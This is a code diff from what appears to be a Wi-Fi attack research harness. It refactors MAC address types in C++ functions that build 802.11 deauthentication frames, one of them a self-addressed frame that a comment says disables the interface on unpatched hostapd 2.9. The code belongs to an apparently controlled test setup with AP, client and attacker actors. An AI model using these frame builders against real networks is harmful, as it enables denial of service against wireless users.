@@ -3,6 +3,7 @@
 #include <tins/tins.h>
 
 #include "attacks/DoS_soft/deauth/deauth.h"
+#include "attacks/mc_mitm/wifi_util.h"
 #include "attacks/components/setup_connections.h"
 #include "net_parser/dot11_defs.h"
 #include "ex_program/hostapd/hostapd_helper.h"
@@ -18,9 +19,9 @@ using namespace filesystem;
 using namespace Tins;
 using namespace chrono;
 
-RadioTap make_deauth(const HWAddress<6> &ap_mac, const HWAddress<6> &sta_mac) {
-	Dot11Deauthentication frame(sta_mac, ap_mac);
-	frame.addr3(ap_mac);  // BSSID
+RadioTap make_deauth(const MacAddr &ap_mac, const MacAddr &sta_mac) {
+	Dot11Deauthentication frame(tins_mac(sta_mac), tins_mac(ap_mac));
+	frame.addr3(tins_mac(ap_mac));  // BSSID
 	frame.reason_code(dot11::REASON_CLASS3_FRAME_NONASSOC); // required by sme_event_unprot_disconnect
 	RadioTap rt{};
 	rt.inner_pdu(frame);
@@ -33,9 +34,9 @@ RadioTap make_deauth(const HWAddress<6> &ap_mac, const HWAddress<6> &sta_mac) {
 //		- unpatched hostapd 2.9 processes it -> triggers nl80211 INTERFACE-DISABLED, breaking the client's SA Query
 // - on MODERN kernels (5.x+): mac80211 appears to filter SA=own_addr frames before they reach hostapd
 //   The hostapd 2.10 patch (silently drop SA==own_addr before processing)
-RadioTap make_cve_deauth(const HWAddress<6> &ap_mac) {
-	Dot11Deauthentication frame(ap_mac, ap_mac); // DA=AP, SA=AP (self-addressed)
-	frame.addr3(ap_mac);
+static RadioTap make_cve_deauth(const MacAddr &ap_mac) {
+	Dot11Deauthentication frame(tins_mac(ap_mac), tins_mac(ap_mac)); // DA=AP, SA=AP (self-addressed)
+	frame.addr3(tins_mac(ap_mac));
 	frame.reason_code(dot11::REASON_CLASS3_FRAME_NONASSOC);
 	RadioTap rt{};
 	rt.inner_pdu(frame);
@@ -51,8 +52,8 @@ void run_attack(RunStatus &rs) {
 	const auto &att_cfg = rs.config().at("attack_config");
 	rs.start_observers();
 
-	const HWAddress<6> ap_mac(rs.get_actor("ap").get(SK::mac));
-	const HWAddress<6> sta_mac(rs.get_actor("client").get(SK::mac));
+	const MacAddr ap_mac = rs.get_actor("ap").get(SK::mac);
+	const MacAddr sta_mac = rs.get_actor("client").get(SK::mac);
 	const string iface = rs.get_actor("attacker").get(SK::iface);
 
 	interruptible_sleep(seconds(att_cfg.at("sleep_before_sec")));
